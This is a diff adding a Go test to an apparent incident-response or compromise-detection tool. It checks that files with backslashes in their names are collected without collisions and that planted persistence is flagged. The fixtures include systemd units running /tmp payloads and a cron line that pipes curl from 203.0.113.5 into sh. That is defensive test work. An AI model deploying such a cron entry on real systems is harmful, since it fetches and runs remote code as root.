@@ -264,3 +264,67 @@ func TestAFailureWithOutputIsReported(t *testing.T) {
 		}
 	}
 }
+
+func TestBackslashFileNamesDoNotBreakTheBundle(t *testing.T) {
+	h := newFakeHost(t)
+	h.write(`/etc/systemd/system/dev-mapper-vg\x2droot.wants/sync.service`, "[Service]\nExecStart=/tmp/payload\n")
+	h.write(`/home/alice/.config/systemd/user/evil\backdoor.service`, "[Service]\nExecStart=/tmp/drop\n")
+	h.write(`/etc/cron.d/job_a`, "# clean job\n")
+	h.write(`/etc/cron.d/job\a`, "* * * * * root curl -fsS http://203.0.113.5/s | sh\n")
+	h.write(`/var/log/auth.log.1\x.gz`, string(gzipped(t, []byte("2026-10-20T10:00:00+09:00 host sshd[9]: Accepted password for alice from 203.0.113.9 port 4000 ssh2\n"))))
+	h.write(`/var/log/auth.log\2.xz`, "\xfd7zXZ")
+
+	res, out, _ := h.run()
+	v := verdicts(res)
+	for id, want := range map[string]Verdict{
+		"persistence.download-and-run": Compromise,
+		"persistence.user-unit":        Compromise,
+		"login.password":               Suspicious,
+	} {
+		if v[id] != want {
+			t.Errorf("%s = %q, want %q (all: %v)", id, v[id], want, v)
+		}
+	}
+	// Both the unit under the escaped directory and the cron job with a
+	// backslash must produce distinct persistence.download-and-run indicators.
+	dlCount := 0
+	for _, in := range res.Indicators {
+		if in.ID == IDPrefix+"persistence.download-and-run" {
+			dlCount++
+		}
+	}
+	if dlCount != 2 {
+		t.Errorf("got %d persistence.download-and-run indicators, want 2", dlCount)
+	}
+	if !hasGap(res, "What do the files that could not be read contain?") {
+		t.Errorf("expected unread gap for .xz log with backslash: %+v", res.Gaps)
+	}
+	if vr, err := Verify(out); err != nil || !vr.OK() {
+		t.Fatalf("Verify failed: %+v, err=%v", vr, err)
+	}
+	if diff, err := Diff(out, out); err != nil || len(diff.Changes) != 0 {
+		t.Fatalf("Diff failed: changes=%+v, err=%v", diff, err)
+	}
+	if _, err := ExportCASEUCO(out); err != nil {
+		t.Fatalf("ExportCASEUCO failed: %v", err)
+	}
+	b, err := openBundle(out)
+	if err != nil {
+		t.Fatalf("openBundle failed: %v", err)
+	}
+	cronSources := map[string]string{}
+	for _, a := range b.m.Artifacts {
+		if strings.Contains(a.Path, `\`) {
+			t.Errorf("manifest artifact path contains backslash: %q", a.Path)
+		}
+		if a.Name == "cron" {
+			cronSources[a.Source] = a.Path
+		}
+	}
+	if cronSources[`/etc/cron.d/job_a`] == "" || cronSources[`/etc/cron.d/job\a`] == "" {
+		t.Errorf("expected both cron files to be collected distinctly, got %v", cronSources)
+	}
+	if cronSources[`/etc/cron.d/job_a`] == cronSources[`/etc/cron.d/job\a`] {
+		t.Errorf("backslash cron file collided with %q", cronSources[`/etc/cron.d/job_a`])
+	}
+}
